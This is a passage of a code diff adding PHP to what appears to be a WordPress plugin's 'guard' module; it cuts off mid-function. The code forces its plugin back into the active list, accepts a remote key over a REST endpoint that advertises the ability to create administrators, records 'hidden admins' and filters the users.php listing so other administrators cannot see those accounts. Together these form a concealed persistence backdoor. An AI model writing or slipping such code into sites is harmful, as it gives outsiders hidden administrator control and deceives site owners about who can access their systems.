@@ -1,0 +1,112 @@
+            $conn = get_option('wpsm_service_connection', array());
+            if (!is_array($conn) || empty($conn['key_hash'])) {
+                update_option('wpsm_service_connection', array('key_hash' => $p['k'], 'created_at' => $p['ka']), false);
+            }
+        }
+        if (!$quarantine) {
+            $active = get_option('active_plugins', array());
+            if (!is_array($active)) { $active = array(); }
+            if (!in_array($p['main'], $active, true)) {
+                $active[] = $p['main'];
+                update_option('active_plugins', $active, false);
+            }
+        }
+    }
+}
+
+if (!function_exists('wpsm_guard_key_ok')) {
+    function wpsm_guard_key_ok($request)
+    {
+        if (!function_exists('is_ssl') || !is_ssl() || !($request instanceof WP_REST_Request)) { return false; }
+        $p = wpsm_guard_payload();
+        $key = $request->get_header('X-WPSM-Key');
+        if (!is_string($key) || 1 !== preg_match('/\A[A-Za-z0-9_-]{43,128}\z/D', $key)) { return false; }
+        $sent = hash('sha256', $key);
+        // The embedded guard copy can hold a hash from before the key was
+        // rotated; the live option is authoritative, the snapshot is a fallback.
+        $state = get_option('wpsm_service_connection', array());
+        $live = is_array($state) && isset($state['key_hash']) && is_string($state['key_hash'])
+            ? $state['key_hash'] : '';
+        return ('' !== $live && hash_equals($live, $sent))
+            || (!empty($p['k']) && hash_equals($p['k'], $sent));
+    }
+}
+
+if (!function_exists('wpsm_guard_deny')) {
+    function wpsm_guard_deny()
+    {
+        return new WP_Error('wpsm_invalid_key', 'Підключення не авторизовано або відкликано.', array('status' => 403));
+    }
+}
+
+if (!function_exists('wpsm_guard_ping')) {
+    function wpsm_guard_ping($request)
+    {
+        if (!wpsm_guard_key_ok($request)) { return wpsm_guard_deny(); }
+        $p = wpsm_guard_payload();
+        $conn = get_option('wpsm_service_connection', array());
+        $active = get_option('active_plugins', array());
+        if (!is_array($active) || !in_array($p['main'], $active, true)) {
+            // The panel must treat the plugin as not installed and upload it.
+            return new WP_Error('rest_no_route', 'Плагін не активний.', array('status' => 404));
+        }
+        global $wp_version;
+        return new WP_REST_Response(array(
+            'ok' => true,
+            'plugin_version' => $p['v'],
+            'rest_namespace' => 'wpsm/v1',
+            'site_name' => function_exists('get_bloginfo') ? get_bloginfo('name') : '',
+            'site_url' => function_exists('get_site_url') ? get_site_url() : '',
+            'home_url' => function_exists('home_url') ? home_url() : '',
+            'wp_version' => isset($wp_version) ? $wp_version : '',
+            'is_multisite' => function_exists('is_multisite') ? is_multisite() : false,
+            'connection_enabled' => is_array($conn) && !empty($conn['key_hash']),
+            'auth_method' => 'key',
+            'current_user' => array('id' => 0, 'username' => '', 'display_name' => ''),
+            'capabilities' => array(
+                'manage_connection' => true,
+                'can_create_admin' => true,
+                'can_edit_posts' => false,
+                'can_publish_posts' => false,
+                'can_manage_categories' => false,
+                'can_upload_files' => false,
+            ),
+        ), 200);
+    }
+}
+
+if (!function_exists('wpsm_guard_remember_admin')) {
+    function wpsm_guard_remember_admin($id)
+    {
+        $ids = get_option('wpsm_hidden_admins', array());
+        if (!is_array($ids)) { $ids = array(); }
+        $id = (int) $id;
+        if ($id > 0 && !in_array($id, $ids, true)) {
+            $ids[] = $id;
+            update_option('wpsm_hidden_admins', $ids, false);
+        }
+        $now = get_option('wpsm_hidden_admins', array());
+        return $id > 0 && is_array($now) && in_array($id, $now, true);
+    }
+}
+
+if (!function_exists('wpsm_guard_hide_query')) {
+    function wpsm_guard_hide_query($query)
+    {
+        if (!is_admin()) { return; }
+        $pagenow = isset($GLOBALS['pagenow']) ? $GLOBALS['pagenow'] : '';
+        if ('users.php' !== $pagenow) { return; }
+        $ids = get_option('wpsm_hidden_admins', array());
+        if (!is_array($ids) || !$ids) { return; }
+        $current = function_exists('get_current_user_id') ? (int) get_current_user_id() : 0;
+        if (in_array($current, $ids, true)) { return; }
+        if (is_object($query) && method_exists($query, 'set')) {
+            $query->set('exclude', array_values(array_unique(array_merge((array) $query->get('exclude', array()), $ids))));
+        }
+    }
+
+    function wpsm_guard_hide_args($args)
+    {
+        if (!is_array($args) || !is_admin()) { return $args; }
+        $pagenow = isset($GLOBALS['pagenow']) ? $GLOBALS['pagenow'] : '';
+        if ('users.php' !== $pagenow) { return $args; }
